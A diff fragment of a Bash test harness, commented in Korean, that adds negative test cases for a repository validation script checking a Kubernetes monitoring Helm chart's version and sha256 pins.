+  "+[FAIL] 17.12 MON-objects — $MON_L Role/monitoring/k8s-monitoring-alloy-operator-leader-election-role: 객체 집합" "$MON_NO"
+# (F9) 17.0 release-info 판 ≠ kustomization 판 — kustomize 패치로 렌더의 release-info build_info version만 바꾼다
+mon_helm_case mon-ver-mismatch ".patches += [{\"target\": {\"kind\": \"ConfigMap\", \"name\": \"k8s-monitoring-release-info\"}, \"patch\": \"- op: replace\\n  path: /data/self-reporting-metric.prom\\n  value: |\\n    grafana_kubernetes_monitoring_build_info{version=\\\"4.4.9\\\", namespace=\\\"monitoring\\\"} 1\\n\"}]" - \
+  "+[FAIL] 17.0 MON-render — $MON_L: 차트 판 — release-info build_info version '4.4.9' ≠ kustomization helmCharts 'k8s-monitoring' version '4.5.0'" "$MON_NO"
+# (F8) 저장소 루트 통과 꼴 — 임시 트리 tests/에 validate.sh 사본 · 실제 platform/monitoring 사본(helm · 네트워크) · ES 픽스처
+if any_selected mon-root-helm-ok; then
+  if mon_helm_tree mon-root-helm-ok && mkdir -p "$MON_T/tests" && cp -- "$VALIDATE" "$MON_T/tests/validate.sh" && cp -R -- "$MON_FIXES/secrets" "$MON_FIXES/platform" "$MON_T/"; then
+    if command -v kustomize >/dev/null 2>&1 && command -v helm >/dev/null 2>&1; then
+      run_case mon-root-helm-ok "$MON_T" 1 --script "$MON_T/tests/validate.sh" "$MON_OK" '+chart tgz = 기록값(4.5.0' '+values 대조(목적지 3' '-[FAIL] 17.'
+    else
+      run_case mon-root-helm-ok "$MON_T" 1 --script "$MON_T/tests/validate.sh" '+17 MON — 도구 없음'
+    fi
+  else
+    fail_case mon-root-helm-ok '루트 사본 트리(실제 platform/monitoring · ES) 준비 실패'
+  fi
+else
+  skip_cases mon-root-helm-ok
+fi
 MON_PINS_COPY="$TMP/validate.mon-pins.sh"
-mon_pins_prep() { # 원본의 ^MON_CHART_PINS= 줄이 정확히 하나일 때만 그 줄을 다른 64 hex로 바꾼 사본을 만든다
+MON_PINS_COPY2="$TMP/validate.mon-pins-norow.sh"
+mon_pins_prep() { # <바꿀 값(작은따옴표 안 글자)> <사본 경로> — 원본의 ^MON_CHART_PINS= 줄이 정확히 하나일 때만 그 줄의 값을 바꾼 사본을 만든다
   local n
   n=$(grep -c '^MON_CHART_PINS=' "$VALIDATE" || true)
   [[ $n == 1 ]] || return 1
-  mkdir -p "$TMP" && sed "s/^MON_CHART_PINS=.*/MON_CHART_PINS='4.5.0=$AK_Z64'/" "$VALIDATE" > "$MON_PINS_COPY" || return 1
-  [[ $(grep -c "^MON_CHART_PINS='4.5.0=$AK_Z64'\$" "$MON_PINS_COPY") == 1 ]]
+  mkdir -p "$TMP" && sed "s/^MON_CHART_PINS=.*/MON_CHART_PINS='$1'/" "$VALIDATE" > "$2" || return 1
+  [[ $(grep -c "^MON_CHART_PINS='$1'\$" "$2") == 1 ]]
 }
 if any_selected mon-chart-pin; then
-  if mon_pins_prep; then
+  if mon_pins_prep "4.5.0=$AK_Z64" "$MON_PINS_COPY"; then
     mon_helm_case mon-chart-pin - "$MON_PINS_COPY" "+[FAIL] 17.0 MON-render — platform/monitoring/kustomization.yaml helmCharts 'k8s-monitoring' 4.5.0: 차트 tgz sha256" "$MON_NO"
   else
     fail_case mon-chart-pin "validate.sh 사본(MON_CHART_PINS 줄) 준비 실패"
   fi
 else
   skip_cases mon-chart-pin
+fi
+# (F9) MON_CHART_PINS에 그 판 행이 없는 사본(다른 판 행만) — 받기 전에 실패한다
+if any_selected mon-chart-pin-norow; then
+  if mon_pins_prep "4.4.0=$AK_Z64" "$MON_PINS_COPY2"; then
+    mon_helm_case mon-chart-pin-norow - "$MON_PINS_COPY2" "+[FAIL] 17.0 MON-render — platform/monitoring/kustomization.yaml helmCharts 'k8s-monitoring' 4.5.0: 차트 tgz 기록값 없음" "$MON_NO"
+  else
+    fail_case mon-chart-pin-norow "validate.sh 사본(MON_CHART_PINS 줄) 준비 실패"
+  fi
+else
+  skip_cases mon-chart-pin-norow
 fi
 
 # --- 작성자(봇) 경로 lint: positive 트리 + diff 입력 ---------------------------------
